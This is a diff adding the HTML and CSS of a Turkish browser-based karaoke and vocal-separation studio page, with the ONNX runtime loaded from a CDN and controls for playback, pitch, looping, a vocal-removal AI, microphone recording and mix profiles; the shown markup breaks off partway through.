@@ -1,0 +1,1198 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>VOCALTUNE SECOVVV • Web Karaoke &amp; Stüdyo</title>
+<style>
+  :root {
+    --bg: #0a0d14;
+    --panel: #121824;
+    --panel-elev: #172030;
+    --border: #1f2a3d;
+    --cyan: #00f0ff;
+    --green: #00ff9d;
+    --amber: #ffb800;
+    --crimson: #ff3366;
+    --text: #eaf2ff;
+    --muted: #7b8ba3;
+    --mono: 'Consolas', 'JetBrains Mono', 'Fira Code', monospace;
+  }
+  * { box-sizing: border-box; -webkit-tap-highlight-color: transparent; }
+  html, body {
+    margin: 0;
+    min-height: 100vh;
+    background: radial-gradient(circle at top right, #111c30 0%, var(--bg) 60%);
+    color: var(--text);
+    font-family: 'Segoe UI', system-ui, -apple-system, sans-serif;
+    overflow-x: hidden;
+  }
+  body {
+    display: flex;
+    flex-direction: column;
+    max-width: 1180px;
+    margin: 0 auto;
+    padding: 12px 14px 20px;
+    gap: 11px;
+  }
+  button { font-family: inherit; cursor: pointer; }
+  button:disabled { opacity: 0.45; cursor: not-allowed; }
+  input[type="range"] {
+    -webkit-appearance: none;
+    appearance: none;
+    width: 100%;
+    height: 6px;
+    border-radius: 4px;
+    background: var(--bg);
+    outline: none;
+    cursor: pointer;
+  }
+  input[type="range"]::-webkit-slider-thumb {
+    -webkit-appearance: none;
+    appearance: none;
+    width: 16px;
+    height: 16px;
+    border-radius: 50%;
+    background: var(--thumb-color, var(--cyan));
+    border: 2px solid #0a0d14;
+    box-shadow: 0 0 8px var(--thumb-color, var(--cyan));
+    cursor: pointer;
+  }
+  input[type="range"]::-moz-range-thumb {
+    width: 16px;
+    height: 16px;
+    border-radius: 50%;
+    background: var(--thumb-color, var(--cyan));
+    border: 2px solid #0a0d14;
+    cursor: pointer;
+  }
+  .hidden { display: none !important; }
+  .mono { font-family: var(--mono); }
+
+  /* HEADER */
+  .topbar {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    gap: 10px;
+    flex-wrap: wrap;
+    background: var(--panel);
+    border: 1px solid var(--border);
+    border-radius: 13px;
+    padding: 10px 14px;
+  }
+  .brand-title {
+    font-family: var(--mono);
+    font-size: 17px;
+    font-weight: 900;
+    letter-spacing: 1.2px;
+    color: var(--cyan);
+  }
+  .brand-sub {
+    font-family: var(--mono);
+    font-size: 9.5px;
+    color: var(--green);
+    margin-top: 2px;
+  }
+  .top-actions {
+    display: flex;
+    align-items: center;
+    gap: 7px;
+    flex-wrap: wrap;
+  }
+  .chip-btn {
+    background: var(--panel-elev);
+    color: var(--muted);
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    padding: 7px 11px;
+    font-family: var(--mono);
+    font-size: 10px;
+    font-weight: 800;
+    text-decoration: none;
+    display: inline-flex;
+    align-items: center;
+    gap: 5px;
+    transition: all 0.16s;
+  }
+  .chip-btn:hover { border-color: var(--cyan); color: var(--text); }
+  .chip-btn.cyan {
+    background: rgba(0, 240, 255, 0.14);
+    border-color: rgba(0, 240, 255, 0.8);
+    color: var(--cyan);
+  }
+  .chip-btn.green {
+    background: rgba(0, 255, 157, 0.16);
+    border-color: var(--green);
+    color: var(--green);
+  }
+  .chip-btn.amber {
+    background: rgba(255, 184, 0, 0.16);
+    border-color: var(--amber);
+    color: var(--amber);
+  }
+  .chip-btn.crimson {
+    background: rgba(255, 51, 102, 0.18);
+    border-color: var(--crimson);
+    color: var(--crimson);
+  }
+
+  /* WELCOME SCREEN */
+  .welcome-wrap {
+    display: flex;
+    flex-direction: column;
+    gap: 14px;
+    padding: 6px 0;
+  }
+  .section-kicker {
+    font-family: var(--mono);
+    font-size: 11px;
+    font-weight: 800;
+    letter-spacing: 1px;
+    color: var(--muted);
+  }
+  .mode-grid {
+    display: grid;
+    grid-template-columns: repeat(2, 1fr);
+    gap: 14px;
+  }
+  @media (max-width: 720px) { .mode-grid { grid-template-columns: 1fr; } }
+  .mode-card {
+    background: linear-gradient(180deg, var(--panel-elev), var(--panel));
+    border: 1.5px solid rgba(0, 240, 255, 0.65);
+    border-radius: 14px;
+    padding: 18px;
+    display: flex;
+    flex-direction: column;
+    justify-content: space-between;
+    gap: 14px;
+    cursor: pointer;
+    transition: transform 0.14s, border-color 0.2s, box-shadow 0.2s;
+  }
+  .mode-card:hover {
+    transform: translateY(-2px);
+    box-shadow: 0 10px 26px rgba(0, 240, 255, 0.14);
+    border-color: var(--cyan);
+  }
+  .mode-card.karaoke {
+    border-color: rgba(0, 255, 157, 0.65);
+  }
+  .mode-card.karaoke:hover {
+    border-color: var(--green);
+    box-shadow: 0 10px 26px rgba(0, 255, 157, 0.14);
+  }
+  .mode-card-head {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    gap: 8px;
+  }
+  .mode-card-title {
+    font-family: var(--mono);
+    font-size: 15.5px;
+    font-weight: 900;
+    color: var(--cyan);
+  }
+  .mode-card.karaoke .mode-card-title { color: var(--green); }
+  .badge {
+    font-family: var(--mono);
+    font-size: 9.5px;
+    font-weight: 800;
+    padding: 4px 8px;
+    border-radius: 6px;
+    border: 1px solid var(--cyan);
+    background: rgba(0, 240, 255, 0.15);
+    color: var(--cyan);
+  }
+  .badge.amber { border-color: var(--amber); background: rgba(255, 184, 0, 0.16); color: var(--amber); }
+  .badge.green { border-color: var(--green); background: rgba(0, 255, 157, 0.16); color: var(--green); }
+  .mode-desc {
+    font-size: 12.5px;
+    line-height: 1.55;
+    color: rgba(234, 242, 255, 0.88);
+    margin: 0;
+  }
+  .mode-cta {
+    width: 100%;
+    text-align: center;
+    padding: 11px;
+    border-radius: 9px;
+    font-family: var(--mono);
+    font-size: 11px;
+    font-weight: 900;
+    border: 1.2px solid var(--cyan);
+    background: rgba(0, 240, 255, 0.16);
+    color: var(--cyan);
+  }
+  .mode-card.karaoke .mode-cta {
+    border-color: var(--green);
+    background: rgba(0, 255, 157, 0.16);
+    color: var(--green);
+  }
+  .drop-note {
+    font-family: var(--mono);
+    font-size: 10.5px;
+    color: var(--muted);
+    background: var(--panel);
+    border: 1px dashed var(--border);
+    border-radius: 10px;
+    padding: 10px 14px;
+    text-align: center;
+  }
+  .drop-note.dragover {
+    border-color: var(--cyan);
+    color: var(--cyan);
+    background: rgba(0, 240, 255, 0.08);
+  }
+
+  /* STUDIO PANEL */
+  .panel {
+    background: var(--panel);
+    border: 1px solid var(--border);
+    border-radius: 12px;
+    padding: 13px 14px;
+    display: flex;
+    flex-direction: column;
+    gap: 10px;
+  }
+  .row-between {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    gap: 8px;
+    flex-wrap: wrap;
+  }
+  .row-gap {
+    display: flex;
+    align-items: center;
+    gap: 7px;
+    flex-wrap: wrap;
+  }
+
+  /* PLAYER CARD */
+  .track-name {
+    font-size: 14px;
+    font-weight: 700;
+    color: var(--text);
+    white-space: nowrap;
+    overflow: hidden;
+    text-overflow: ellipsis;
+  }
+  .track-meta {
+    font-family: var(--mono);
+    font-size: 10px;
+    color: var(--green);
+    margin-top: 2px;
+  }
+  .play-circle {
+    width: 44px;
+    height: 44px;
+    border-radius: 50%;
+    border: 1.5px solid var(--cyan);
+    background: rgba(0, 240, 255, 0.18);
+    color: var(--cyan);
+    font-size: 16px;
+    display: inline-flex;
+    align-items: center;
+    justify-content: center;
+    flex-shrink: 0;
+    transition: transform 0.1s, background 0.15s;
+  }
+  .play-circle:hover { background: rgba(0, 240, 255, 0.3); }
+  .play-circle:active { transform: scale(0.95); }
+
+  canvas#spectrumCanvas {
+    width: 100%;
+    height: 48px;
+    display: block;
+    background: rgba(6, 9, 15, 0.55);
+    border-radius: 7px;
+  }
+  .time-pitch-row {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    gap: 8px;
+    flex-wrap: wrap;
+    font-family: var(--mono);
+    font-size: 10.5px;
+  }
+  .mini-btn {
+    background: var(--bg);
+    color: var(--muted);
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    padding: 4px 9px;
+    font-family: var(--mono);
+    font-size: 10px;
+    font-weight: 800;
+    transition: all 0.14s;
+  }
+  .mini-btn:hover { border-color: var(--cyan); color: var(--text); }
+  .mini-btn.active-cyan { background: rgba(0, 240, 255, 0.18); border-color: var(--cyan); color: var(--cyan); }
+  .mini-btn.active-green { background: rgba(0, 255, 157, 0.18); border-color: var(--green); color: var(--green); }
+  .mini-btn.active-amber { background: rgba(255, 184, 0, 0.18); border-color: var(--amber); color: var(--amber); }
+  .mini-btn.active-crimson { background: rgba(255, 51, 102, 0.2); border-color: var(--crimson); color: var(--crimson); }
+
+  .loop-row {
+    display: flex;
+    align-items: center;
+    gap: 6px;
+  }
+  .loop-row .mini-btn { flex: 1; text-align: center; padding: 5px 6px; }
+  .loop-row .loop-clear { flex: 0 0 auto; padding: 5px 10px; }
+
+  /* STUDIO TABS */
+  .tabs-bar {
+    display: grid;
+    grid-template-columns: repeat(3, 1fr);
+    gap: 8px;
+    background: var(--panel);
+    border: 1px solid var(--border);
+    border-radius: 12px;
+    padding: 8px;
+  }
+  .tab-btn {
+    background: var(--bg);
+    color: var(--muted);
+    border: 1.2px solid var(--border);
+    border-radius: 9px;
+    padding: 10px 8px;
+    font-family: var(--mono);
+    font-size: 11px;
+    font-weight: 900;
+    letter-spacing: 0.5px;
+    transition: all 0.16s;
+  }
+  .tab-btn:hover { color: var(--text); border-color: var(--cyan); }
+  .tab-btn.active-vokal { background: rgba(0, 240, 255, 0.18); border-color: var(--cyan); color: var(--cyan); }
+  .tab-btn.active-karaoke { background: rgba(0, 255, 157, 0.18); border-color: var(--green); color: var(--green); }
+  .tab-btn.active-rec { background: rgba(255, 51, 102, 0.22); border-color: var(--crimson); color: var(--crimson); }
+  .tab-btn.active-eq { background: rgba(255, 184, 0, 0.18); border-color: var(--amber); color: var(--amber); }
+
+  /* CONTROLS */
+  .seg-grid-3 { display: grid; grid-template-columns: repeat(3, 1fr); gap: 8px; }
+  .seg-grid-4 { display: grid; grid-template-columns: repeat(4, 1fr); gap: 6px; }
+  .seg-grid-2 { display: grid; grid-template-columns: repeat(2, 1fr); gap: 10px; }
+  @media (max-width: 560px) { .seg-grid-2 { grid-template-columns: 1fr; } }
+
+  .slider-block { display: flex; flex-direction: column; gap: 5px; }
+  .slider-head {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    gap: 8px;
+  }
+  .slider-title {
+    font-family: var(--mono);
+    font-size: 11.5px;
+    font-weight: 800;
+    color: var(--text);
+  }
+  .slider-sub { font-size: 10px; color: var(--muted); }
+  .val-pill {
+    font-family: var(--mono);
+    font-size: 11px;
+    font-weight: 900;
+    padding: 3px 8px;
+    border-radius: 6px;
+    border: 1px solid var(--border);
+    background: var(--bg);
+    color: var(--cyan);
+    white-space: nowrap;
+  }
+  .divider { height: 1px; background: var(--border); width: 100%; }
+
+  /* MIC VU METER */
+  .vu-track {
+    flex: 1;
+    min-width: 90px;
+    height: 9px;
+    border-radius: 5px;
+    background: var(--bg);
+    overflow: hidden;
+    border: 1px solid var(--border);
+  }
+  .vu-fill {
+    height: 100%;
+    width: 0%;
+    background: linear-gradient(90deg, var(--green), var(--amber), var(--crimson));
+    transition: width 0.05s linear;
+  }
+
+  /* 10-BAND EQ FADERS */
+  .preset-scroll {
+    display: flex;
+    gap: 6px;
+    overflow-x: auto;
+    padding-bottom: 4px;
+  }
+  .eq-bank {
+    display: grid;
+    grid-template-columns: repeat(10, minmax(46px, 1fr));
+    gap: 6px;
+    overflow-x: auto;
+    padding: 8px 4px;
+    background: rgba(6, 9, 15, 0.45);
+    border: 1px solid var(--border);
+    border-radius: 10px;
+  }
+  .eq-col {
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    gap: 6px;
+  }
+  .eq-db {
+    font-family: var(--mono);
+    font-size: 10px;
+    font-weight: 800;
+    color: var(--cyan);
+  }
+  .eq-slider-wrap {
+    height: 155px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+  }
+  .eq-vertical {
+    width: 145px !important;
+    transform: rotate(-90deg);
+    --thumb-color: var(--cyan);
+  }
+  .eq-freq {
+    font-family: var(--mono);
+    font-size: 10px;
+    font-weight: 700;
+    color: var(--text);
+  }
+
+  /* LYRICS PROMPTER */
+  .lyrics-box {
+    height: 190px;
+    overflow-y: auto;
+    background: var(--bg);
+    border: 1px solid var(--border);
+    border-radius: 9px;
+    padding: 12px 10px;
+    display: flex;
+    flex-direction: column;
+    gap: 6px;
+    scroll-behavior: smooth;
+  }
+  .lyric-line {
+    text-align: center;
+    font-size: 13px;
+    line-height: 1.5;
+    color: rgba(234, 242, 255, 0.78);
+    padding: 4px 8px;
+    border-radius: 6px;
+    cursor: pointer;
+    transition: all 0.18s;
+  }
+  .lyric-line:hover { background: rgba(0, 240, 255, 0.08); }
+  .lyric-line.past { color: rgba(123, 139, 163, 0.5); }
+  .lyric-line.active {
+    color: var(--cyan);
+    font-size: 16px;
+    font-weight: 800;
+    background: rgba(0, 240, 255, 0.14);
+    border: 1px solid rgba(0, 240, 255, 0.45);
+  }
+  .lyric-line.active.rec-mode {
+    color: var(--green);
+    background: rgba(0, 255, 157, 0.14);
+    border-color: rgba(0, 255, 157, 0.5);
+  }
+  .lyrics-empty {
+    margin: auto;
+    text-align: center;
+    font-family: var(--mono);
+    font-size: 11px;
+    color: var(--muted);
+    line-height: 1.6;
+    padding: 14px;
+  }
+
+  /* MODALS & FULLSCREEN OVERLAYS */
+  .overlay {
+    position: fixed;
+    inset: 0;
+    background: rgba(6, 9, 15, 0.94);
+    z-index: 1000;
+    display: flex;
+    flex-direction: column;
+    padding: 14px;
+    gap: 10px;
+  }
+  .modal-backdrop {
+    position: fixed;
+    inset: 0;
+    background: rgba(4, 7, 12, 0.82);
+    z-index: 1100;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    padding: 14px;
+  }
+  .modal-card {
+    width: 100%;
+    max-width: 520px;
+    background: var(--panel);
+    border: 1.2px solid var(--cyan);
+    border-radius: 14px;
+    padding: 16px;
+    display: flex;
+    flex-direction: column;
+    gap: 12px;
+    max-height: 85vh;
+  }
+  .hud-input {
+    flex: 1;
+    background: var(--bg);
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    padding: 9px 11px;
+    color: var(--text);
+    font-family: var(--mono);
+    font-size: 12px;
+    outline: none;
+  }
+  .hud-input:focus { border-color: var(--cyan); }
+  .search-results {
+    overflow-y: auto;
+    max-height: 300px;
+    display: flex;
+    flex-direction: column;
+    gap: 6px;
+  }
+  .search-item {
+    background: var(--bg);
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    padding: 9px 11px;
+    cursor: pointer;
+    transition: border-color 0.15s;
+  }
+  .search-item:hover { border-color: var(--cyan); }
+
+  /* FULLSCREEN STAGE LYRICS */
+  .stage-lyrics-box {
+    flex: 1;
+    overflow-y: auto;
+    padding: 36px 14px;
+    display: flex;
+    flex-direction: column;
+    gap: 14px;
+    scroll-behavior: smooth;
+  }
+  .stage-lyrics-box .lyric-line { font-size: 17px; }
+  .stage-lyrics-box .lyric-line.active { font-size: 26px; padding: 12px 16px; }
+
+  /* COUNTDOWN OVERLAY */
+  .countdown-num {
+    font-family: var(--mono);
+    font-size: 86px;
+    font-weight: 900;
+    color: var(--green);
+    text-shadow: 0 0 28px rgba(0, 255, 157, 0.55);
+  }
+
+  .status-msg {
+    font-family: var(--mono);
+    font-size: 10.5px;
+    padding: 7px 10px;
+    border-radius: 7px;
+    background: rgba(0, 255, 157, 0.08);
+    border: 1px solid rgba(0, 255, 157, 0.35);
+    color: var(--green);
+  }
+  .status-msg.warn {
+    background: rgba(255, 184, 0, 0.1);
+    border-color: rgba(255, 184, 0, 0.45);
+    color: var(--amber);
+  }
+  .status-msg.err {
+    background: rgba(255, 51, 102, 0.12);
+    border-color: rgba(255, 51, 102, 0.45);
+    color: var(--crimson);
+  }
+
+  .toast {
+    position: fixed;
+    bottom: 18px;
+    right: 18px;
+    background: var(--cyan);
+    color: #061018;
+    padding: 9px 15px;
+    border-radius: 9px;
+    font-family: var(--mono);
+    font-size: 11.5px;
+    font-weight: 900;
+    opacity: 0;
+    pointer-events: none;
+    transition: opacity 0.25s;
+    z-index: 1500;
+  }
+  .toast.show { opacity: 1; }
+  /* AI PROGRESS BAR */
+  .ai-bar-wrap {
+    display: flex;
+    flex-direction: column;
+    gap: 6px;
+    background: rgba(0, 240, 255, 0.06);
+    border: 1px solid rgba(0, 240, 255, 0.4);
+    border-radius: 9px;
+    padding: 8px 10px;
+  }
+  .ai-progress-track {
+    width: 100%;
+    height: 7px;
+    border-radius: 4px;
+    background: var(--bg);
+    overflow: hidden;
+  }
+  .ai-progress-fill {
+    height: 100%;
+    width: 0%;
+    background: linear-gradient(90deg, var(--cyan), var(--green));
+    transition: width 0.15s linear;
+  }
+</style>
+<script src="https://cdn.jsdelivr.net/npm/onnxruntime-web@1.20.1/dist/ort.all.min.js"></script>
+</head>
+<body>
+
+  
+  <input type="file" id="aiTrackInput" accept="audio/*" class="hidden">
+  <input type="file" id="karaokeTrackInput" accept="audio/*" class="hidden">
+  <input type="file" id="lrcFileInput" accept=".lrc,.txt,text/plain" class="hidden">
+  <input type="file" id="onnxFileInput" accept=".onnx" class="hidden">
+
+  
+  <header class="topbar">
+    <div>
+      <div class="brand-title">VOCALTUNE SECOVVV</div>
+      <div id="engineSubtitle" class="brand-sub">WEB AUDIO STÜDYO MOTORU • GERÇEK ZAMANLI DSP</div>
+    </div>
+    <div class="top-actions">
+      <span id="aiTopBadge" class="chip-btn amber" onclick="openAiModelAction()" title="ONNX AI MDX-Net Model Durumu">⚡ AI HAZIRLA</span>
+      <button id="btnLoadLocalOnnx" class="chip-btn" onclick="document.getElementById('onnxFileInput').click()" title="Bilgisayarından kendi .onnx modelini yükle">📂 .ONNX</button>
+      <button id="btnMainMenu" class="chip-btn cyan hidden" onclick="returnToMainMenu()">← ANA MENÜ</button>
+      <button id="btnResetAll" class="chip-btn hidden" onclick="resetAll()">SIFIRLA</button>
+      <a class="chip-btn cyan" href="index.html">⟵ ANASAYFAYA DÖN</a>
+    </div>
+  </header>
+
+  
+  <main id="welcomeScreen" class="welcome-wrap">
+    <div class="section-kicker">ÇALIŞMA MODUNU SEÇ</div>
+    <div class="mode-grid">
+      <div class="mode-card" onclick="pickTrack(false)">
+        <div style="display:flex;flex-direction:column;gap:10px;">
+          <div class="mode-card-head">
+            <span class="mode-card-title">AI VOKAL SİLİCİ (MDX-NET)</span>
+            <span id="welcomeAiBadge" class="badge">AI + DSP</span>
+          </div>
+          <p class="mode-desc">
+            Normal bir şarkı (MP3, WAV, M4A, FLAC, OGG) seç. Android uygulamanla aynı ONNX MDX-Net yapay zeka modeli HuggingFace'ten otomatik iner (bir kez önbelleklenir) ve vokali stüdyo kalitesinde temizler.
+          </p>
+          <div id="welcomeAiSpecs" class="mono" style="font-size:10px;color:var(--green);">
+            İlk kullanımda ~60 MB MDX-Net modeli otomatik indirilir ve tarayıcıda saklanır (veya üstten 📂 .ONNX seçebilirsin).
+          </div>
+        </div>
+        <div class="mode-cta">+ NORMAL ŞARKI SEÇ (AI MDX-NET AKTİF)</div>
+      </div>
+
+      <div class="mode-card karaoke" onclick="pickTrack(true)">
+        <div style="display:flex;flex-direction:column;gap:10px;">
+          <div class="mode-card-head">
+            <span class="mode-card-title">HAZIR KARAOKE ALTYAPI</span>
+            <span class="badge amber">ORİJİNAL KALİTE</span>
+          </div>
+          <p class="mode-desc">
+            Vokalsiz/enstrümantal karaoke dosyasını seç. Vokal silici devre dışı kalır; müzik %100 orijinal kalitede çalar, senkron şarkı sözleriyle hemen söyleyip canlı miks yapabilirsin.
+          </p>
+        </div>
+        <div class="mode-cta">+ HAZIR ALTYAPI SEÇ (DİREKT KARAOKE)</div>
+      </div>
+    </div>
+
+    <div id="dropZone" class="drop-note">
+      🎵 Şarkı dosyanı doğrudan bu alana sürükleyip bırakabilirsin (MP3, WAV, M4A, OGG, FLAC) • Tüm ses işleme tarayıcında yerel yapılır, sunucuya dosya yüklenmez.
+    </div>
+  </main>
+
+  
+  <section id="studioScreen" class="hidden" style="display:flex;flex-direction:column;gap:11px;">
+
+    
+    <div class="panel">
+      <div class="row-between">
+        <div style="min-width:0;flex:1;">
+          <div id="trackTitle" class="track-name">Parça Seçilmedi</div>
+          <div id="trackMeta" class="track-meta">44100 Hz • STEREO DSP</div>
+        </div>
+        <div class="row-gap">
+          <button class="mini-btn" onclick="changeCurrentTrack()">DEĞİŞTİR</button>
+          <button id="btnPlayPause" class="play-circle" onclick="togglePlayPause()" title="Oynat / Duraklat">▶</button>
+        </div>
+      </div>
+
+      <div id="aiProgressBox" class="ai-bar-wrap hidden">
+        <div class="row-between">
+          <span id="aiProgressLabel" class="mono" style="font-size:10px;font-weight:800;color:var(--cyan);">⚡ AI VOKAL AYRIŞTIRILIYOR...</span>
+          <div class="row-gap">
+            <span id="aiProgressPct" class="mono" style="font-size:10.5px;font-weight:900;color:var(--cyan);">%0</span>
+            <button class="mini-btn active-crimson" onclick="cancelAiJob()">✕ İPTAL</button>
+          </div>
+        </div>
+        <div class="ai-progress-track"><div id="aiProgressFill" class="ai-progress-fill"></div></div>
+      </div>
+
+      <canvas id="spectrumCanvas" width="720" height="96"></canvas>
+
+      <input type="range" id="seekSlider" min="0" max="1000" value="0" style="--thumb-color:var(--cyan);">
+
+      <div class="time-pitch-row">
+        <span id="curTimeText" style="color:var(--cyan);">00:00</span>
+        <div class="row-gap">
+          <button class="mini-btn" onclick="changePitch(-1)" style="color:var(--amber);">−</button>
+          <button id="btnPitchReset" class="mini-btn" onclick="setPitch(0)">TON: 0</button>
+          <button class="mini-btn" onclick="changePitch(1)" style="color:var(--amber);">+</button>
+        </div>
+        <span id="durTimeText" style="color:var(--muted);">00:00</span>
+      </div>
+
+      <div class="loop-row">
+        <span id="loopLabel" class="mono" style="font-size:9.5px;font-weight:800;color:var(--muted);">LOOP</span>
+        <button id="btnLoopA" class="mini-btn" onclick="setLoopA()">A İŞARETLE</button>
+        <button id="btnLoopB" class="mini-btn" onclick="setLoopB()">B İŞARETLE</button>
+        <button id="btnLoopClear" class="mini-btn active-crimson loop-clear hidden" onclick="clearLoop()">✕</button>
+      </div>
+    </div>
+
+    
+    <nav class="tabs-bar">
+      <button id="tabVokal" class="tab-btn active-vokal" onclick="switchTab('VOKAL')">VOKAL</button>
+      <button id="tabKaraoke" class="tab-btn" onclick="switchTab('KARAOKE')">KARAOKE</button>
+      <button id="tabEq" class="tab-btn" onclick="switchTab('EQ')">MASTER EQ</button>
+    </nav>
+
+    
+    <div id="paneVokal" style="display:flex;flex-direction:column;gap:11px;">
+      <div id="directKaraokeNotice" class="panel hidden">
+        <div class="mono" style="color:var(--green);font-size:12.5px;font-weight:900;">HAZIR KARAOKE ALTYAPI AKTİF</div>
+        <p class="mode-desc">
+          Seçtiğin vokalsiz altyapı %100 orijinal kalitede çalınır. Vokal silici otomatik devre dışıdır.
+        </p>
+        <div class="seg-grid-2">
+          <button class="chip-btn green" style="justify-content:center;padding:10px;" onclick="switchTab('KARAOKE')">● KARAOKE'YE GİT</button>
+          <button class="chip-btn cyan" style="justify-content:center;padding:10px;" onclick="returnToMainMenu()">← ANA MENÜ</button>
+        </div>
+      </div>
+
+      <div id="vocalDspPanel" class="panel">
+        <div class="row-between">
+          <div>
+            <div class="mono" style="font-size:11px;font-weight:800;color:var(--muted);">VOKAL AYRIŞTIRICI</div>
+            <div id="aiModelSpecsText" class="mono" style="font-size:9.5px;color:var(--green);margin-top:2px;">ONNX MDX-Net • HuggingFace / Yerel .onnx destekli</div>
+          </div>
+          <div class="row-gap">
+            <button id="btnRunAiNow" class="mini-btn active-cyan" onclick="runAiSeparationForCurrentTrack(true)">⚡ AI AYRIŞTIR</button>
+            <button id="btnSwapStems" class="mini-btn active-amber hidden" onclick="swapAiStems()">⇄ TERS</button>
+          </div>
+        </div>
+
+        <div class="seg-grid-3">
+          <button id="modeHafif" class="mini-btn" style="padding:9px 4px;" onclick="setDspMode('HAFIF')">HAFİF</button>
+          <button id="modeStudyo" class="mini-btn active-amber" style="padding:9px 4px;" onclick="setDspMode('STUDYO')">STÜDYO</button>
+          <button id="modeUltra" class="mini-btn" style="padding:9px 4px;" onclick="setDspMode('ULTRA')">ULTRA</button>
+        </div>
+        <div id="dspModeDesc" class="mono" style="font-size:10px;color:var(--muted);">
+          Dengeli karaoke — bas ve yan enstrümanları korur
+        </div>
+
+        <div class="slider-block">
+          <div class="slider-head">
+            <div>
+              <div class="slider-title">VOKAL SİLİCİ (KARAOKE)</div>
+              <div id="vocalRemSub" class="slider-sub">Merkez vokali bastırır, bas ve yan enstrümanları korur</div>
+            </div>
+            <span id="valVocalRem" class="val-pill" style="color:var(--crimson);border-color:rgba(255,51,102,0.5);">%0</span>
+          </div>
+          <input type="range" id="slVocalRem" min="0" max="100" value="0" style="--thumb-color:var(--crimson);">
+        </div>
+
+        <div class="divider"></div>
+
+        <div class="slider-block">
+          <div class="slider-head">
+            <div>
+              <div class="slider-title">VOKAL ÖNE ÇIKAR (MÜZİK SİLİCİ)</div>
+              <div class="slider-sub">Yan enstrümanları bastırır, vokali izole eder</div>
+            </div>
+            <span id="valVocalIso" class="val-pill" style="color:var(--green);border-color:rgba(0,255,157,0.5);">%0</span>
+          </div>
+          <input type="range" id="slVocalIso" min="0" max="100" value="0" style="--thumb-color:var(--green);">
+        </div>
+
+        <div class="divider"></div>
+
+        <button id="btnExportInst" class="chip-btn green" style="width:100%;justify-content:center;padding:10px;" onclick="exportInstrumentalWav()">
+          💾 TEMİZ ALTYAPIYI KAYDET (.WAV)
+        </button>
+        <div id="instExportStatus" class="status-msg hidden"></div>
+      </div>
+    </div>
+
+    
+    <div id="paneKaraoke" class="hidden" style="display:flex;flex-direction:column;gap:11px;">
+
+      
+      <div class="panel">
+        <div class="row-between">
+          <div>
+            <div class="mono" style="color:var(--amber);font-size:12px;font-weight:900;">MİKROFON &amp; KAYIT</div>
+            <div id="recSubText" class="mono" style="font-size:10px;color:var(--muted);margin-top:2px;">
+              Müzik ve sesini ayrı kanallara kaydeder
+            </div>
+          </div>
+          <div class="row-gap">
+            <button id="btnCancelRec" class="chip-btn hidden" onclick="cancelRecording()">✕ İPTAL</button>
+            <button id="btnRecToggle" class="chip-btn green" onclick="handleRecButton()">● KAYDA BAŞLA</button>
+          </div>
+        </div>
+
+        <div class="row-gap">
+          <span class="mono" style="font-size:9.5px;font-weight:800;color:var(--muted);">MIC</span>
+          <div class="vu-track"><div id="micVuFill" class="vu-fill"></div></div>
+          <button id="btnCountdown" class="mini-btn" onclick="toggleCountdown()">3-2-1: YOK</button>
+          <button id="btnMonitor" class="mini-btn" onclick="toggleMicMonitor()">MONİTÖR: OFF</button>
+        </div>
+
+        
+        <div style="background:var(--bg);border:1px solid var(--border);border-radius:9px;padding:9px;display:flex;flex-direction:column;gap:7px;">
+          <div class="row-between">
+            <span class="mono" style="font-size:9.5px;font-weight:800;color:var(--muted);">ÇIKIŞ / GECİKME PROFİLİ</span>
+            <span id="routeLabelText" class="mono" style="font-size:9.5px;font-weight:900;color:var(--amber);">HOPARLÖR (0 ms)</span>
+          </div>
+          <div class="seg-grid-3">
+            <button id="routeBt" class="mini-btn" onclick="selectOutputRoute('BLUETOOTH')">BLUETOOTH</button>
+            <button id="routeWired" class="mini-btn" onclick="selectOutputRoute('WIRED')">KABLOLU</button>
+            <button id="routeSpeaker" class="mini-btn active-amber" onclick="selectOutputRoute('SPEAKER')">HOPARLÖR</button>
+          </div>
+          <button id="btnCalibLatency" class="mini-btn active-cyan" style="width:100%;padding:7px;" onclick="runLatencyCalibration()">
+            📏 KULAKLIK GECİKMESİNİ ÖLÇ (BIP TESTİ)
+          </button>
+          <div id="calibStatusMsg" class="mono hidden" style="font-size:9.5px;color:var(--green);"></div>
+        </div>
+
+        <div class="seg-grid-2">
+          <div class="slider-block">
+            <div class="slider-head">
+              <span class="slider-title" style="font-size:10px;color:var(--muted);">MÜZİK SESİ</span>
+              <span id="valLiveMusic" class="mono" style="font-size:10.5px;font-weight:800;color:var(--cyan);">%100</span>
+            </div>
+            <input type="range" id="slLiveMusic" min="0" max="150" value="100" style="--thumb-color:var(--cyan);">
+          </div>
+          <div class="slider-block">
+            <div class="slider-head">
+              <span class="slider-title" style="font-size:10px;color:var(--muted);">MİKROFON SESİ</span>
+              <span id="valMicGain" class="mono" style="font-size:10.5px;font-weight:800;color:var(--amber);">%115</span>
+            </div>
+            <input type="range" id="slMicGain" min="0" max="250" value="115" style="--thumb-color:var(--amber);">
+          </div>
+        </div>
+
+        <div id="recStatusMsg" class="status-msg hidden"></div>
+      </div>
+
+      
+      <div id="draftMixPanel" class="panel hidden" style="border-color:rgba(0,240,255,0.6);">
+        <div class="row-between">
+          <span id="draftHeaderTitle" class="mono" style="color:var(--cyan);font-size:11.5px;font-weight:900;">CANLI MİKS</span>
+          <div class="row-gap">
+            <button id="btnDraftComp" class="mini-btn active-amber" onclick="toggleDraftComp()">COMP: ON</button>
+            <button id="btnDraftGate" class="mini-btn active-green" onclick="toggleDraftGate()">GATE: ON</button>
+          </div>
+        </div>
+
+        <input type="range" id="slDraftSeek" min="0" max="1000" value="0" style="--thumb-color:var(--cyan);">
+
+        
+        <div class="seg-grid-4">
+          <button id="profKuru" class="mini-btn" onclick="setVocalProfile('KURU')">KURU</button>
+          <button id="profStudyo" class="mini-btn active-green" onclick="setVocalProfile('STUDYO')">STÜDYO</button>
+          <button id="profKonser" class="mini-btn" onclick="setVocalProfile('KONSER')">KONSER</button>
